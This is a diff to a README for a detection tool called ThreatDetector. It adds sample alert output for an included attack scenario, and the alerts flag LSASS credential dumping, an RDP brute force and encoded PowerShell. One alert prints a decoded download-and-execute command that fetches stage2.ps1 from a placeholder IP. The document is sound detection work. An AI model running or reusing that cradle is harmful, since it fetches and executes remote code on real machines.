@@ -42,6 +42,27 @@ Try it with the included attack scenario (RDP brute force → encoded PowerShell
 dotnet run --project src/ThreatDetector.Cli -- samples/attack-scenario.jsonl
 ```
 
+```
+Analysed 23 events with 6 rules: 6 alert(s)
+==============================================================================
+[CRITICAL] WTD-006 Possible credential dumping: LSASS memory access
+  host: SRV-APP-02   time: 2026-12-07 09:12:40Z   MITRE: T1003.001
+  pd64.exe opened lsass.exe with access 0x1fffff, which allows reading credentials from memory.
+    sourceImage     C:\Users\Public\pd64.exe
+    grantedAccess   0x1fffff
+
+[CRITICAL] WTD-001 Brute force succeeded: failed logons followed by a successful logon
+  host: SRV-APP-02   time: 2026-12-07 09:08:05Z   MITRE: T1110.001
+  12 failed logons for 'administrator' from 203.0.113.77 within 10 minutes, then a successful logon.
+
+[HIGH] WTD-003 PowerShell run with an encoded command
+  host: SRV-APP-02   time: 2026-12-07 09:10:00Z   MITRE: T1059.001, T1027
+    decodedCommand  IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/stage2.ps1')
+...
+```
+
+The benign events in the same file (a normal `-File` PowerShell script, a signed service in Program Files, a single mistyped password, Microsoft Defender reading LSASS) raise no alerts. The test suite has 29 tests.
+
 ## Design
 
 ```
